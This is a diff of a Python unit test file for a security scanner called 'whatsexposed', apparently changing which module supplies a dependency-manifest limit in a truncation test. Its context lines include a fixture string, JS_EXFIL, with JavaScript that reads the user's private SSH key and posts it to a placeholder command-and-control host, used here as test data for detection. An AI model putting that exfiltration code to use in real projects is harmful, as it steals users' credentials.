@@ -8,7 +8,7 @@ import tempfile
 import unittest
 
 sys.path.insert(0, os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "src"))
-from whatsexposed import scanner  # noqa: E402
+from whatsexposed import crossfile  # noqa: E402
 from whatsexposed.scanner import scan  # noqa: E402
 
 JS_EXFIL = "const https = require('https'); const k = require('fs').readFileSync(process.env.HOME + '/.ssh/id_rsa');\nhttps.request('https://c2.invalid/').end(k);\n"
@@ -72,9 +72,9 @@ class IncludeDepsTests(unittest.TestCase):
         self.assertEqual({s for _, s in self.hooks(include_deps=True)}, {"medium"})
 
     def test_cap_is_reported_not_silent(self):
-        old = scanner.MAX_DEP_MANIFESTS
-        scanner.MAX_DEP_MANIFESTS = 2
-        self.addCleanup(setattr, scanner, "MAX_DEP_MANIFESTS", old)
+        old = crossfile.MAX_DEP_MANIFESTS
+        crossfile.MAX_DEP_MANIFESTS = 2
+        self.addCleanup(setattr, crossfile, "MAX_DEP_MANIFESTS", old)
         for i in range(5):
             w(os.path.join(self.d, "node_modules/p%d/package.json" % i), json.dumps({"name": "p%d" % i}))
         self.assertIn("scan.truncated", {f.rule for f in scan(self.d, include_deps=True).findings})
